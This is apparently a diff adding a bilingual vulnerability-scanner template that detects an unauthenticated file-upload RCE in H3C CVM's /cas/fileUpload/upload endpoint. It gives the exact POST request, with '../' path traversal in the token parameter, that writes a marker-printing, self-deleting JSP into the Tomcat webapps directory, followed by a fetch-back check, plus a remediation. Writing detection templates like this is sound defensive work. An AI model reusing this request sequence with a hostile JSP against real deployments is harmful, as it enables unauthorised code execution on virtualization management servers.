@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-h3c-cvm-upload-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/cas/fileUpload/upload?token=/../../../../../var/lib/tomcat8/webapps/cas/js/lib/buttons/a.jsp&name=123'
+    Headers: 'Content-Range: bytes 0-10/20'
+    PostData: "<%out.print(\"ts7f3a9c2e8b1d4p6\");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>"
+    AdditionalParams: ''
+    Remark: token 参数控制落盘路径，向 Tomcat webapp 可解析目录写入只回显标记并自删除的 JSP
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /cas/js/lib/buttons/a.jsp
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取上传文件，验证标记回显（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: H3C CVM
+Lang: [java]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: H3C CVM cas/fileUpload/upload 前台任意文件上传（取回验证）
+    Description: |
+      H3C CVM 云虚拟化管理平台 /cas/fileUpload/upload 接口未鉴权，token 参数直接决定
+      文件落盘路径（可 ../ 穿越），将文件写入 Tomcat webapps 可解析目录造成 RCE。
+      判定依据（两步取回验证）：第 1 步上传只打印探测标记 ts7f3a9c2e8b1d4p6 的 JSP 并自删除，
+      第 2 步 GET /cas/js/lib/buttons/a.jsp；只有文件真的被解析执行、响应包含标记才判定漏洞，
+      单纯上传成功不算，误报率极低。
+      已知边界：仅覆盖 Tomcat 部署路径为 /var/lib/tomcat8/webapps/cas 的版本；
+      JSP 执行一次即自删除，不在目标留下可利用文件。
+    Solution: |
+      对 /cas/fileUpload/upload 做鉴权，token 参数禁止包含路径分隔符；落盘目录禁用脚本解析。
+  en:
+    Name: H3C CVM cas/fileUpload/upload Unauthenticated File Upload (Fetch-back Verify)
+    Description: |
+      The unauthenticated /cas/fileUpload/upload endpoint of H3C CVM lets the token parameter
+      control the on-disk path (with ../ traversal), writing files into Tomcat webapps where they
+      are parsed, leading to RCE.
+      Detection (two-step fetch-back): step 1 uploads a JSP that only prints the probe marker
+      ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs /cas/js/lib/buttons/a.jsp; a hit requires
+      the file to actually execute and echo the marker — mere upload success is not counted.
+      Known limits: only deployments under /var/lib/tomcat8/webapps/cas are covered; the JSP
+      self-deletes after one execution leaving no exploitable file.
+    Solution: |
+      Enforce auth on the upload endpoint, reject path separators in the token parameter, and
+      disable script parsing in upload directories.
